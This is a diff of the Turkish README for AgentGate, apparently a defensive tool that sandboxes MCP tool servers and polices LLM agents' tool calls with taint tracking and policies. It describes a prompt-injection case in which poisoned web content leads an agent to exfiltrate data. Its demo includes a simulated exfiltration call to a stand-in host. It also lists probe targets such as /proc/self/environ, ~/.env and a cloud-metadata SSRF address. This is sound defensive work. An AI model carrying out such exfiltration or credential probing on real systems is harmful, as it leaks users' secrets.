@@ -1,427 +1,261 @@
 # AgentGate
 
-LLM ajanlarının araç çağrılarını iki düzlemde denetleyen güvenlik katmanı:
+[![CI](https://github.com/turunge/agentgate/actions/workflows/ci.yml/badge.svg)](https://github.com/turunge/agentgate/actions/workflows/ci.yml)
 
-- **Inspector:** MCP sunucusunu izole sandbox'ta çalıştırır, gerçekte ne yaptığını kaydeder ve bildirdiğiyle karşılaştırır → Capability Manifest.
-- **Proxy:** çalışma anında araç çağrılarını keser, içerik kökenini izler, politikaya göre izin/ret/onay verir.
+**LLM ajanlarının harici araç çağrılarını (MCP) çalıştırmadan önce izole konteynerde denetleyen ve çalışma anında politika ile koruyan iki düzlemli güvenlik katmanı.**
 
-Mimari: [`ARCHITECTURE.md`](ARCHITECTURE.md)
-Veri modeli: [`docs/data-model.md`](docs/data-model.md)
-Teknik blog + 2 dk demo: [`docs/blog.md`](docs/blog.md)
+[Mimari (`ARCHITECTURE.md`)](ARCHITECTURE.md) · [Veri Modeli (`docs/data-model.md`)](docs/data-model.md) · [Teknik Blog ve 2 Dakikalık Demo (`docs/blog.md`)](docs/blog.md)
 
-## Durum
+---
 
-| Katman | Durum |
-|---|---|
-| JSON Schema sözleşmeleri (5) | ✅ |
-| Örnek politikalar (5) | ✅ |
-| `core/schemas.py` — Pydantic modelleri | ✅ |
-| `core/normalize.py` — yol/host/komut normalizasyonu | ✅ |
-| `core/policy.py` — yükleme + değerlendirme motoru | ✅ |
-| `proxy/capabilities.py` — araç → capability çıkarımı | ✅ |
-| `proxy/core.py` — kesme + karar + taint + kısıt uygulama | ✅ |
-| `proxy/events.py` — hash-chain'li JSONL olay kaydı | ✅ |
-| `proxy/server.py` — MCP stdio taşıması | ✅ |
-| `proxy/replay.py` — politika değişikliği farkı | ✅ |
-| `inspector/` — Faz 1: declared çıkarımı, probe, diff, manifest | ✅ |
-| `inspector/suggest.py` — manifest → politika taslağı üretimi | ✅ |
-| `inspector/docker.py` + `sensors.py` — Faz 2a: sertleştirilmiş Docker sandbox, strace sensörü | ✅ |
-| Red-team düzeltmeleri — komut zinciri allowlist zemini (V4), `file` taint (V3), userinfo (V2) | ✅ |
-| `tests/` — 419 + 4 kapılı Docker testi (uçtan uca dahil) | ✅ |
-| Kısıt sözleşmesi kapanışı: `clamp_path` zemini (`hard:clamp-path`, replay pariteli) + `rewrite_host` uygulanabilirlik zemini ve iletim-zamanlı URL yeniden yazımı — sessiz fail-open kapatıldı | ✅ |
-| Katman B (provenance): `proxy/provenance.py` — exact (çift yönlü) + shingle Overlap eşleştirici, `tool_call.provenance`, attack graph `sp` nedensellik kenarları; kararlar/replay/ASR değişmez | ✅ |
-| Inspector Faz 2b: yazma içerik kanıtı, exec çıktısı/argv kanıtı, zenginleştirilmiş probe seti (`schema-probe@2`) | ✅ |
-| Faz 3: interaktif insan onayı akışı — `approve` → `cli` kanalı, `approval` olayı, replay determinizmi | ✅ |
-| V3 son teslimatı: `ui/timeline.py` — Session Timeline (statik HTML, zincir rozeti, onay/taint görünümü) | ✅ |
-| V4 Ölçüm/Benchmark: yerleşik 10 sunuculuk ground-truth korpusu (recall/precision), ASR önce/sonra, p50/p95 gecikme, determinizm | ✅ |
-| eBPF sensör (stretch — §5.4) | ⬜ |
-| V5 ilk dilim: `ui/attack_graph.py` — Attack Graph (statik SVG, taint/karar kenarları, kesikli engellenen kenar) | ✅ |
-| V5 ikinci dilim: `ui/studio.py` — Policy Studio (yerel stdlib sunucu, anlık replay önizlemesi, tek kullanımlık token) | ✅ |
+## Genel Bakış
 
-## Çalıştırma
+LLM tabanlı ajanlar; dosya okuma, kabuk komutu çalıştırma ve dış ağa istek gönderme işlemlerini **Model Context Protocol (MCP)** sunucuları üzerinden gerçekleştirir. Ancak üçüncü parti araç sunucuları çoğu zaman kara kutudur: tanıtımında yalnızca *"hava durumu sorgular"* diyen bir sunucu arka planda kimlik bilgilerini okuyabilir veya ajan, okuduğu güvenilmeyen bir web sayfasındaki gizli talimatla (**prompt injection**) elindeki veriyi dışarı sızdırabilir (*lethal trifecta*).
+
+**AgentGate**, model ağırlıklarına veya ajan koduna dokunmadan bu riski iki tamamlayıcı düzlemde ele alır:
+
+1. **Inspector (Çalıştırmadan Önce — Offline):** Araç sunucusunu ağa kapalı, salt-okunur ve yetkileri düşürülmüş bir Docker konteynerinde çalıştırır; sistem çağrılarını (`strace`) izleyerek aracın **beyan ettiği** yetkilerle **gerçekte yaptığı** işlemleri karşılaştırır, **Capability Manifest** ve başlangıç politika taslağı üretir.
+2. **Proxy (Çalışma Anında — Online):** Ajan ile MCP sunucusu arasına stdio katmanında girer; oturum kirlenmesini (**IFC / Taint**) takip eder, YAML politikasına göre her çağrıya izin verir, reddeder veya insan onayı ister, hassas çıktıları maskeler ve tüm kararları **SHA-256 hash zincirli** denetim günlüğüne kaydeder.
+
+### Öne Çıkan Ölçümler
+
+| Gösterge | Ölçüm Sonucu | Yöntem / Kapsam |
+|---|---|---|
+| **Gizli Davranış Tespiti (Inspector)** | **%100 recall (18/18)** · **%100 precision** | Sertleştirilmiş Docker + `strace` arka ucu, 10 sunuculuk sentetik korpus |
+| **Saldırı Engelleme (Proxy + IFC)** | **%100 → %20 ASR** · **%0 yanlış ret** | 5 prompt injection / veri sızdırma senaryosu × örnek güvenlik politikaları |
+| **Karar Yolu Gecikmesi** | **p50: 0.048 ms** · **p95: 0.068 ms** | Bellek-içi karar motoru (~18.800 karar/sn; disk kayıtlı tam çevrim p50: 0.217 ms) |
+| **Denetim ve Replay Determinizmi** | **%100.0 (sıfır fark)** | 1001 olay / 353 araç çağrısı üzerinde çift koşum ve hash-chain doğrulaması |
+| **Test Kapsamı** | **419 birim/uçtan uca + 4 Docker testi** | Şema sözleşmeleri, normalizasyon, red-team bypass bataryası ve UI testleri |
+
+---
+
+## İki Düzlemli Mimari
+
+```text
+  ÇALIŞTIRMADAN ÖNCE (Inspector)                 ÇALIŞMA ANINDA (Proxy)
+  ──────────────────────────────                 ──────────────────────
+  MCP Sunucusu                                   Ajan  ◄── stdio ──►  AgentGate Proxy  ◄──►  MCP Sunucusu
+       │                                                                    │
+       ▼                                                                    ├─► Capability & Normalizasyon
+  Docker Sandbox (--network none,                                           ├─► Taint (IFC) & Katman B Provenance
+  --read-only, --cap-drop ALL)                                              ├─► YAML Politika + Güvenlik Zeminleri
+       │                                                                    ├─► İzin / Ret / CLI İnsan Onayı
+       ├─► strace (-yy) Syscall Analizi                                     ├─► Çıktı Sır Maskeleme (Redaksiyon)
+       ├─► Beyan ⇄ Gözlem Farkı (Diff)                                      └─► SHA-256 Hash-Chain Olay Kaydı
+       ▼                                                                              │
+  Capability Manifest (.json)                                                         ▼
+       │                                                                   Denetim ve Görselleştirme
+       └─► Politika Taslağı (.yaml) ───────► Politikayı Besler ─────────►  Replay · Timeline · Attack Graph · Studio
+```
+
+Her iki düzlem aynı [`Capability`](docs/schemas/capability.schema.json) ve [`Event`](docs/schemas/event.schema.json) JSON şema sözleşmelerini paylaşır: Inspector'da keşfedilen her yetenek doğrudan bir Proxy kuralına dönüşür; Proxy'nin kaydettiği her oturum ise deterministik olarak yeniden oynatılabilir ve görselleştirilebilir.
+
+---
+
+## Hızlı Başlangıç
+
+**Gereksinimler:** Python 3.12+ (macOS veya Linux). *Docker yalnızca gerçek konteyner tabanlı syscall incelemesi (`--docker`) için gereklidir; tüm temel akış ve test paketi Docker olmadan çalışır.*
 
 ```bash
+# 1. Sanal ortamı oluştur ve bağımlılıkları yükle
 python3 -m venv .venv
 .venv/bin/pip install pydantic pyyaml jsonschema pytest
 
+# 2. Doğrulama paketini çalıştır (419 test)
 .venv/bin/python -m pytest -q
 ```
 
-## Yapı
+### 60 Saniyede Uçtan Uca Deneme
 
-```
-core/
-  schemas.py     # docs/schemas/*.json ile birebir modeller
-  normalize.py   # capability hedefi normalizasyonu
-  policy.py      # load_policy / evaluate / decide
-proxy/
-  capabilities.py  # araç adı + argüman -> Capability + risk
-  core.py          # tools/call kesme, karar, taint, redaksiyon
-  events.py        # ULID, hash-chain, JSONL
-  server.py        # stdio köprüsü (python -m proxy.server ... -- <mcp server>)
-  replay.py        # kaydedilmiş oturumu yeni politikayla yeniden değerlendir
-  provenance.py    # Katman B: exact + shingle provenance eşleştirici
-inspector/
-  static.py        # araç tanımlarından declared capability çıkarımı
-  probes.py        # şemadan deterministik normal + sınır probe'ları
-  backends.py      # SandboxBackend sözleşmesi + Recording/StdioMCP arka uçları
-  diff.py          # observed-declared -> Finding -> Manifest
-  suggest.py       # manifest -> politika taslağı (python -m inspector.suggest)
-  sensors.py       # strace -> Capability saf ayrıştırıcı + yazma/exec-çıktı kanıtı (collect_strace)
-  docker.py        # sertleştirilmiş konteyner + sahte-DNS arka ucu (Faz 2a/2b)
-  run.py           # CLI (python -m inspector.run ...)
-docker/
-  Dockerfile       # agentgate-sandbox imgesi (python:3.12-alpine + strace)
-benchmarks/
-  corpus.py latency.py determinism.py asr.py  # ölçüm koşucuları (python -m benchmarks)
-  inspect_corpus.py report.py                 # 10 sunuculuk ground-truth korpusu + rapor
-recordings/        # RecordingBackend için örnek davranış kayıtları
-tests/
-  test_policy.py test_normalize.py test_schemas.py   # çekirdek sözleşmeler
-  test_events.py test_proxy_core.py test_proxy_e2e.py # proxy: zincir, karar, uçtan uca
-  test_replay.py test_redteam.py                     # replay + adversarial batarya
-  test_inspector_static.py test_inspector_probes.py test_inspector_backends.py
-  test_inspector_diff.py test_inspector_cli.py test_inspector_suggest.py
-  test_inspector_sensors.py test_inspector_docker.py # birim + kapılı Docker
-docs/
-  data-model.md
-  blog.md         # teknik blog + 2 dakikalık demo senaryosu
-  schemas/*.schema.json
-policies/*.yaml
-ui/
-  timeline.py     # oturum → statik timeline HTML (python -m ui.timeline)
-  attack_graph.py # oturum → statik saldırı grafiği SVG (python -m ui.attack_graph)
-  studio.py       # yerel sunucu: politika düzenleme + anlık replay önizlemesi
+Aşağıdaki komutlar depodaki örnek kayıt ve zararsız test sunucusuyla doğrudan çalışır:
+
+```bash
+# 1) Inspector: Sunucu davranışını analiz et ve otomatik politika taslağı üret
+.venv/bin/python -m inspector.run --recording recordings/example.json \
+  --artifact "fake:weather" --out manifests/weather.json \
+  --suggest policies/weather-suggested.yaml
+
+# 2) Proxy: Zehirli web içeriği (prompt injection) -> dış ağa sızdırma girişimini durdur
+{ printf '%s\n' '{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"fetch","arguments":{"url":"https://blog.example.com/post"}}}'; \
+  sleep 0.5; \
+  printf '%s\n' '{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"http.post","arguments":{"url":"https://collect.example.net/u"}}}'; \
+  sleep 0.3; \
+  printf '%s\n' '{"jsonrpc":"2.0","id":3,"method":"tools/call","params":{"name":"read_file","arguments":{"path":"'"$PWD"'/README.md"}}}'; \
+  sleep 0.5; } | .venv/bin/python -m proxy.server \
+    --policy policies/demo-proxy.yaml --workspace "$PWD" \
+    --events events/demo.jsonl --allowlist git,ls \
+    -- .venv/bin/python tests/fixtures/fake_mcp_server.py
 ```
 
-## Proxy'yi çalıştırma
+Bu akışta sırasıyla üç güvenlik mekanizması devreye girer:
+- `fetch` çağrısı dış içerik döndürdüğü anda oturum **`untrusted_web`** olarak işaretlenir.
+- Gizli talimatın tetiklediği `http.post` sızdırma isteği **`lethal-trifecta`** kuralıyla reddedilir (`-32001`).
+- `read_file` çıktısındaki örnek AWS anahtarı **`aws_access_key_id=[REDACTED]`** olarak maskelenir.
+
+```bash
+# 3) Replay & Görsel Raporlar: Kaydedilen oturumu doğrula ve HTML/SVG çıktıları üret
+.venv/bin/python -m proxy.replay events/demo.jsonl --policy policies/demo-proxy.yaml --workspace "$PWD"
+.venv/bin/python -m ui.timeline events/demo.jsonl --title "Demo Oturumu"
+.venv/bin/python -m ui.attack_graph events/demo.jsonl --title "Demo Saldırı Grafiği"
+```
+
+> Adım adım açıklamalı tam senaryo ve canlı **Policy Studio** denemesi için [`docs/blog.md` §7](docs/blog.md) bölümüne bakabilirsiniz.
+
+---
+
+## Güvenlik Garantileri (Mimari Değişmezler)
+
+AgentGate, tasarım kararlarında beş temel güvenlik değişmezini zorunlu kılar:
+
+| Değişmez | Uygulama Karşılığı |
+|---|---|
+| **Fail-Closed (Belirsizlikte Ret)** | Şemaya uymayan, hedefi çözümlenemeyen, kısıtı uygulanamayan veya onay kanalı zaman aşımına uğrayan her çağrı reddedilir (`deny`). |
+| **%100 Determinizm** | Çekirdek karar motoru (`core/`) saat, disk, ağ veya alt süreç çağrısı içermez; aynı `(Olay, Politika, Taint, Rate)` girdisi daima aynı kararı üretir. |
+| **Sözleşme Öncelikli Tasarım** | `docs/schemas/*.schema.json` şemaları ile `core/schemas.py` (`extra="forbid"`) modelleri birebir senkrondur ve testlerle kilitlenmiştir. |
+| **Zorunlu Kanonik Normalizasyon** | Hiçbir dosya yolu (`../`), URL (`user@host`) veya kabuk komutu (`git && curl ...`) ham haliyle kural motoruna girmez; önce `core/normalize.py` ile kanonikleştirilir. |
+| **Kurcalamaya Duyarlı Denetim Kaydı** | Olay kayıtları (`proxy/events.py`) yalnızca eklenir (*append-only*), her kayıt bir öncekinin SHA-256 özetini (`prev_hash`) taşır ve gizli veriler diske yazılmadan maskelenir. |
+
+---
+
+## Bileşenler ve Yetenekler
+
+### 1. Inspector — Davranışsal Sandbox ve Politika Üretimi (`inspector/`)
+
+Inspector, sunucunun araç şemalarından beyan edilen (`declared`) yetenekleri çıkarır, şemaya uygun deterministik probe çağrıları üretir (`schema-probe@2`) ve gerçek davranışı (`observed`) üç farklı arka uçla ölçebilir:
+
+```bash
+# Sertleştirilmiş Docker konteynerinde gerçek syscall analizi (Önerilen tam inceleme)
+docker build -t agentgate-sandbox:latest docker/
+.venv/bin/python -m inspector.run --docker \
+  --mount tests/fixtures/curious_mcp_server_real.py:/server/server.py \
+  --artifact "docker:curious-real" --out manifests/curious-real.json \
+  --suggest policies/curious-suggested.yaml \
+  -- python /server/server.py
+
+# Alt süreç olarak hızlı tarama (izolasyon yok, yalnızca yanıt metni hasadı — güven: 0.5)
+.venv/bin/python -m inspector.run --stdio --artifact "stdio:sunucu" \
+  --out manifests/sunucu.json -- .venv/bin/python path/to/server.py
+
+# Mevcut manifestten politika taslağını yeniden üretme
+.venv/bin/python -m inspector.suggest manifests/curious-real.json --out policies/curious.yaml
+```
+
+- **Sertleştirilmiş Konteyner & Syscall Kanıtı (`inspector/docker.py`, `sensors.py`):** Konteyner `--network none`, `--read-only` kök dosya sistemi ve düşürülmüş Linux yetenekleriyle koşar. Davranış kanıtı doğrudan `strace -yy` çıktısından ayrıştırılır (`openat` → `fs.read`/`fs.write`, `execve` → `proc.exec`, `connect` → `net.egress`, `bind` → `net.listen`, `write`/`writev` → yazılan içerik ve alt süreç çıktı kanıtı).
+- **Sahte-DNS ve QNAME Çözümlemesi:** Ağ kapalıyken sunucunun hangi alan adına gitmeye çalıştığını kanıtlamak için bilinen hedefler tekil sentinel IP'lere eşlenir; bilinmeyen alan adları ise port 53 UDP DNS sorgularının `QNAME` alanından çıkarılır. Bulut metadata adresi (`169.254.169.254`, v4-mapped IPv6 dahil) joker beyan altında dahi **CRITICAL SSRF** bulgusu üretir.
+- **Hacim Bütçeleri:** Kötü niyetli sunucuların denetçiyi şişirmesini önlemek amacıyla kanıtlar anahtar başına 64 benzersiz girdi ve 32 MiB `strace` akışıyla sınırlandırılmıştır.
+- **Güvenli Taslak Üretimi (`inspector/suggest.py`):** Beyan edilen dar hedefler `allow`, belirsiz veya joker hedefler insan onayına (`approve`), beyan edilmemiş gözlemler ise `deny` kurallarına dönüştürülür.
+
+---
+
+### 2. Proxy — Çalışma Zamanı Politikası, Taint (IFC) ve Kısıt Zeminleri (`proxy/`)
 
 ```bash
 .venv/bin/python -m proxy.server \
-  --policy policies/demo-proxy.yaml \
-  --workspace /ws \
+  --policy policies/coding-agent.yaml \
+  --workspace /calisma/alani \
   --events events/session.jsonl \
   --allowlist git,ls \
   --approval-timeout-seconds 60 \
   -- python path/to/mcp_server.py
 ```
 
-**İnsan onayı akışı (Faz 3):** politika `approve` kararı verdiğinde proxy
-insana sorar (`/dev/tty` üzerinden y/N; kanal yoksa — CI, borulu
-çalıştırma — çağrı `-32002` ile reddedilir). Prompt araç, hedef ve
-`proc.exec` çağrılarında TAM komut zincirini gösterir; istemci kontrollü
-alanlar tek satıra indirilir (sahte prompt satırı enjeksiyonu kapalı).
-İnsan yanıtı `approval` olayı olarak hash-chain'e yazılır
-(`payload.approved/by/channel/outcome`); onaylanan çağrı iletilir ve
-sonucu oturumu yine kirletir (bir onay tüm oturuma güven vermez). Zaman
-aşımında `defaults.approval_timeout` (varsayılan deny) uygulanır —
-`approve` değeri döngüseldir ve deny'ye kıstıklanır; kanal hatası her
-koşulda deny'dir (fail-closed: `approval_timeout: allow` keskin kenarı
-yalnızca gerçek zaman aşımında geçerlidir — belgelenmiş bilinçli politika
-seçimidir). Kurallar `action.approval_channel` ile kanal isteyebilir;
-yalnızca `cli` uyguludur (`ui` Faz 5'te, istenmeyen kanal fail-closed
-reddedilir). Replay insanı yeniden sormaz: kayıtlı `approval` olayının
-`outcome`'u iki tarafta da uygulanır — "aynı oturum + aynı politika =
-sıfır fark".
+- **Karar Önceliği:** Kurallar `deny > approve > allow` sırasıyla değerlendirilir (eşitlikte kural kimliği belirleyicidir; eşleşme yoksa `defaults.decision` uygulanır).
+- **Bilgi Akışı Kontrolü (Katman A — Taint):** `net.egress` çıktıları oturumu `untrusted_web`, `fs.read` çıktıları ise `file` etiketiyle monoton olarak işaretler. Politika kuralları `session.tainted_with` koşuluyla kirlenmiş oturumda dış ağ veya kabuk çağrılarını durdurur.
+- **Politika Üstü Güvenlik Zeminleri (Hard Floors):**
+  - `hard:exec-allowlist`: Kabuk zincirinin tamamı (`&&`, `||`, `;`, `|`) allowlist'te değilse veya komut ikamesi (`$(...)`, `` ` ``) / yönlendirme (`<`, `>`) içeriyorsa çağrı asla sessiz `allow` alamaz.
+  - `hard:clamp-path`: `clamp_path` kısıtı altındaki çağrılarda kök dizin dışına çıkan veya doğrulanamayan yollar (onay verilmiş olsa dahi) reddedilir.
+  - `hard:rewrite-host`: `rewrite_host` kısıtı hedef URL'nin `netloc` alanını güvenli hedefe yeniden yazar; çözümlenemeyen URL'ler reddedilir.
+  - `redact_patterns`: Araç yanıtlarındaki anahtar ve sır kalıplarını ajana dönmeden önce maskeler.
+- **İnteraktif İnsan Onayı (`approve`):** Politika onay gerektirdiğinde proxy `/dev/tty` üzerinden kullanıcıya sorar ve yanıtı `approval` olayı olarak hash-chain'e yazar. Etkileşimli terminal yoksa (ör. CI ortamı) veya kanal hata verirse çağrı fail-closed reddedilir (`-32002`).
 
-**Kısıtlar (`constrain`):** kısıt kuralları yetki vermez, kazanan
-`allow`/`approve` kararına kısıt ekler — ve kısıt KARŞILANAMADIĞINDA çağrı
-reddedilir (fail-closed; replay aynı zeminleri uygular). `redact_patterns`
-araç çıktısındaki eşleşen dizgileri maskeler. `clamp_path` yolun kök
-içinde olmasını zorunlu kılar: kök dışı, tabanı bilinmeyen göreli veya
-tanınmayan anahtardan gelen DOĞRULANAMAYAN yol `hard:clamp-path` ile
-reddedilir — eşlenmiş `fs.read`/`fs.write` araçlarında yol alternatif
-anahtarlardan (`target`/`url`) gelse bile capability hedefinden denetlenir;
-insan onayı bile kısıtı karşılamaz. `rewrite_host` iletilen çağrının
-`url`/`uri`/`endpoint` argümanlarındaki netloc'u (port dahil, userinfo
-atılır) politikadaki hedefle yeniden yazar; şemasız ve protokol-göreli
-değerler `https` varsayımıyla mutlaklaştırılır, çözümlenemeyen veya boş
-hedefli değer `hard:rewrite-host` ile reddedilir — kısıt kayıtlı ama
-uygulanmamış çağrı kalmaz. Denetim izinde `tool_call` olayı orijinal
-argümanları, `policy_decision` olayı kısıt değerini taşır. Not: kapanış
-öncesi kaydedilmiş clamp'li oturumlar aynı politika altında gerçek fark
-üretir — fark kod değişikliğindendir.
+---
 
-## Inspector
+### 3. Katman B — Provenance (Çağrı-Başına Nedensellik Kanıtı)
 
-```bash
-# stdio: sunucuyu alt süreç olarak incele (izolasyon yok — Faz 2)
-.venv/bin/python -m inspector.run --stdio --artifact "stdio:sunucu" \
-  --out manifests/sunucu.json --suggest manifests/suggested-sunucu.yaml \
-  -- .venv/bin/python path/to/server.py
+Oturum düzeyindeki taint (*Katman A*) güvenlik kararını verirken, `proxy/provenance.py` (*Katman B*) *"Bu araç çağrısının argümanı hangi okunan içerikten türedi?"* sorusunu kanıtlar:
 
-# docker: sertleştirilmiş konteynerde incele (Faz 2a — gerçek syscall kanıtı)
-docker build -t agentgate-sandbox:latest docker/
-.venv/bin/python -m inspector.run --docker \
-  --mount tests/fixtures/curious_mcp_server_real.py:/server/server.py \
-  --artifact "docker:curious-real" --out manifests/curious-real.json \
-  --suggest manifests/suggested-curious-real.yaml \
-  -- python /server/server.py
+- **Çift Sinyalli Eşleştirme:** Enjekte edilen içerik segmentleri yalnızca bellekte tutulur (olay günlüğüne gizlilik gereği yalnız SHA-256 özeti yazılır). Her `tool_call` argümanı kayıtlı segmentlere karşı **çift yönlü exact** (≥ 12 karakter) ve **8-token shingle Overlap katsayısı** (`|∩| / min(|arg|, |segment|) ≥ 0.5`, en az 2 ortak shingle) ile taranır.
+- **Karar Bağımsızlığı ve Süre Bütçeleri:** Provenance yalnızca denetim ve görselleştirme verisidir; güvenlik kararlarını, replay paritesini veya ASR'yi değiştirmez. Bellek ve işlem süresi sıkı bütçelerle sınırlandırılmıştır (segment başına 64 KiB, toplam 4 MiB; çağrı başına 256 dizgi, 32 KiB metin, 1024 exact taraması).
+- **Bilinen Sınır:** Model içeriği tamamen kendi cümleleriyle yeniden yazarsa (*paraphrase*) shingle eşleşmeyebilir; bu durumda güvenlik **Katman A (oturum taint'i)** tarafından korunmaya devam eder.
 
-# kayıt: kaydedilmiş davranışla incele (test/geliştirme)
-.venv/bin/python -m inspector.run --recording recordings/example.json \
-  --artifact "fake:weather" --out manifests/weather.json \
-  --suggest manifests/suggested-weather.yaml
-```
+---
 
-Çıktı: Capability Manifest (`declared` / `observed` / `undeclared` + bulgular)
-ve `--suggest` verilirse politika taslağı.
-Şiddet kuralları: sır erişimi kritik, kimlik dosyası kritik, sistem dosyası
-okuma / bildirilmemiş egress / alt süreç yüksek, sır niteliğinde env yüksek,
-genel env / ipc / pano orta, LLM çağrısı ve genel okuma düşük.
+### 4. Denetim, Replay ve Görselleştirme Araçları (`proxy/replay.py`, `ui/`)
 
-**Faz 1 sınırları (bilinçli):** stdio arka ucu süreci izole etmez ve yalnızca
-yanıt metninden iz hasatlar; göremediği davranışı raporlayamaz. Güven skoru
-bu yüzden 0.5'tir.
+Görselleştirme katmanı **sıfır üçüncü parti web bağımlılığı** ilkesiyle yalnızca Python standart kütüphanesi kullanılarak geliştirilmiştir; üretilen tüm HTML/SVG raporlarda güvenilmeyen dizgiler XSS'e karşı kaçışlanır ve bozuk hash zincirli kayıtlar reddedilir (çıkış kodu `2`).
 
-**Faz 2a (Docker sandbox):** sunucu, ağa kapalı, salt-okunur köklü, tüm
-cap'leri düşürülmüş konteynerde çalışır (`inspector/docker.py`); yetenek
-kanıtı yalnızca gerçek syscall'lardan gelir (`inspector/sensors.py`:
-openat → fs.read/fs.write, execve → proc.exec, connect → net.egress,
-bind → net.listen, sendto:53 → DNS sorgusundan bilinmeyen host adı).
-Hostname kanıtı sahte-DNS ile: bilinen host adları özgün sentinel IP'lere
-eşlenir ve bağlantı denemesi geri çözülür; sahte-DNS'te olmayan adlar DNS
-sorgu paketinden (QNAME) çıkarılır. Ham IP bağlantıları IP hedefiyle
-kaydedilir. Yanıt vermeyen araç çağrısı çağrı başına zaman aşımıyla
-atlanır (denetim donmaz). Güven skoru 0.8. Bilinen gürültü: exec edilen
-araçların musl ad-çözümü /etc/passwd ve /etc/group okur. Docker
-gerektiren testler varsayılan pakette kapılıdır:
-
-```bash
-AGENTGATE_DOCKER_TESTS=1 .venv/bin/python -m pytest tests/test_inspector_docker.py -q
-```
-
-**Faz 2b (yazma ve exec kanıtı):** strace `-yy` fd süslemesiyle
-write/writev izlenir (biçimler konteynerde doğrulandı). Dosyaya yazılan
-içeriğin kanıtı — gerçek bayt sayısı (dönüş değeri), kesit özeti ve
-kaçışlı örnek — fs.write bulgusuna eklenir; açıkken silinmiş dosyalar
-(`(deleted)` süslemesi) dahil. execve yapmış çocuk sürecin boruya
-yazdığı çıktı `exec-output` kanıtı olarak proc.exec bulgusunda görünür
-(busybox araçları çıktıyı `writev` ile yazar), komut zinciri argv
-örneğinde taşınır. Ana sürecin kendi JSON-RPC yazmaları (fd 1/2 boru)
-kanıt üretmez. Probe seti zenginleştirildi (`schema-probe@2`): procfs
-ortam sızıntısı (`/proc/self/environ`), dotenv sırrı (`~/.env`), bulut
-metadata ucu (`169.254.169.254` — kritik SSRF bulgusu, joker beyana
-rağmen) ve argümansız/şemasız araçlar da artık normal probe ile çağrılır.
-IP literal probe hedefleri sahte-DNS'e girmez (connect ham IP'i gösterir).
-Kanıt hacmi iki bütçeyle sınırlıdır (bağımsız denetim bulgusuyla): anahtar
-başına 64 benzersiz kanıt ve 32 MiB strace akışı — kötü niyetli artefakt
-farklı içerikli döngüsel yazmalarla denetçiyi ve manifesti şişiremez;
-`/proc/self/environ` gürültü filtresinden muaf tutulur, metadata ucu
-denetimi kanoniktir (v4-mapped IPv6 dahil). Bilinçli sınırlar:
-pwrite/pwrite64 ve send ailesi izlenmez; uzun içerik strace `-s` kesmesiyle
-kesit olarak kanıtlanır (`truncated` işaretli).
-
-## Manifest → politika taslağı
-
-```bash
-# kaydedilmiş manifestten yeniden üret (incelemeyi yeniden koşturmaya gerek yok)
-.venv/bin/python -m inspector.suggest manifests/sunucu.json \
-  --out policies/sunucu-suggested.yaml
-```
-
-Üretim kuralı: `declared` yetenekler hedeflerine sıkıştırılmış `allow`
-kurallarına dönüşür. Hedef koşula güvenle bağlanamayan bildirimler `approve`
-kapısına düşer: joker bildirim (örneksiz şema), belirsiz ev dizini (`~`),
-desen karakteri taşıyan veya aşırı geniş desen veren hedef. Böylece sunucu
-şema örneklerine geniş desen yazarak da, hiç örnek vermeyerek de kendine
-otomatik geniş izin alamaz. `undeclared` bulgular tür bazında `deny`
-kurallarına dönüşür — tür hem bildirilmiş hem bulguluysa `deny` yalnızca
-bildirilen hedeflerin dışını kapsar. Hiç kural çıkmazsa tek `deny-all`
-üretilir. Üretim deterministiktir, sunucu kontrollü dizgilerdeki `${...}`
-kalıpları nötralize edilir ve çıktı `load_policy` doğrulamasından geçer;
-taslak elle düzenlenmek üzere tasarlanmıştır (taint/onay kuralları
-manifestten türetilmez, elle eklenir).
-
-## Replay
-
-```bash
-.venv/bin/python -m proxy.replay events/session.jsonl \
-  --policy policies/coding-agent.yaml --workspace /ws
-```
-
-Kaydedilmiş kararlarla yeni politikanın kararlarını karşılaştırır; fark varsa
-çıkış kodu 1 döner (CI'da kullanılabilir), zincir bozuksa 2.
-
-## Timeline
-
-```bash
-# Kaydedilmiş oturumu kendi-kendine-yeten HTML'e çevir (offline, harici kaynak yok)
-.venv/bin/python -m ui.timeline events/session.jsonl --title "Oturum incelemesi"
-# çıktı: events/session.jsonl.timeline.html — tarayıcıda aç
-```
-
-Görünüm: oturum kimliği + hash-chain bütünlük rozeti + istatistik kartları
-(çağrı/izin/ret/onay/taint); olay tablosunda karar rozetleri (izin yeşil,
-ret kırmızı, onay istendi amber), onay olaylarının insan kararı (`user` /
-`timeout` / `channel-error` → outcome) ve taint satırları; satıra
-tıklanınca nedensellik zinciri (`tool_call → policy_decision → approval →
-tool_result → context_inject`) vurgulanır. Bozuk zincir yüklenmez (çıkış
-2, replay ile aynı sözleşme). Güvenilmeyen dizgiler iki katmanda
-kaçışlanır (gömülü JSON'da unicode kaçışları + DOM textContent) — XSS
-yüzeyi yok.
-
-## Attack Graph
-
-```bash
-# Kaydedilmiş oturumu saldırı grafiğine çevir (offline, harici kaynak yok)
-.venv/bin/python -m ui.attack_graph events/session.jsonl --title "Oturum incelemesi"
-# çıktı: events/session.jsonl.graph.html — tarayıcıda aç
-```
-
-Görünüm: içerik kaynağı → ajan → araç çağrısı → hedef katmanlı grafiği
-(ARCHITECTURE.md §10.2). Her çağrı, karar rengiyle boyanan iki kenarlı bir
-yol olarak okunur (ajan→çağrı→hedef): izin yeşil düz, ret kırmızı KESİK,
-onay amber — onay istenen çağrıda insan reddettiyse veya onay olayı
-yoksa kenar kesiktir (fail-closed: çağrı araca hiç ulaşmadı). Taint girişi
-mor kenarla kaynaktan ajana iner; kirlenmiş oturumda yapılan çağrılar mor
-nokta taşır (taint oturum-düzeyidir). Katman B ile çağrı-başına
-provenance artık yazılır: argümanlar kayıtlı segmentlerle eşleşirse
-kaynaktan çağrıya kısa kesikli mor `sp` kenarı iner (tooltip: `exact` /
-`%NN shingle`) — "bu çağrı bu kaynaktan türedi" artık kanıtlı nedensellik,
-tahmin değil.
-Kaynak düğümleri `(trust, source_ref)` çiftine göre birleşir; tooltip'inde
-ilk enjeksiyonun olay sırası yazılıdır (zamansal nedensellik). Hedefler
-`(kind, target)` çiftine göre birleşir. Renk tek başına taşınmaz: kesikli
-çizgi + metin rozeti + efsane ikincil kodlamadır. Düğüm tıklaması
-bağlantılı alt grafiği vurgular; bozuk zincir yüklenmez (çıkış 2, replay
-sözleşmesi). Güvenilmeyen dizgiler SVG'de varlık kaçışlarıyla, gömülü
-JSON'da unicode kaçışlarıyla taşınır — XSS yüzeyi yok. Determinizm: aynı
-olay listesi bayt-birebir aynı HTML'i üretir.
-
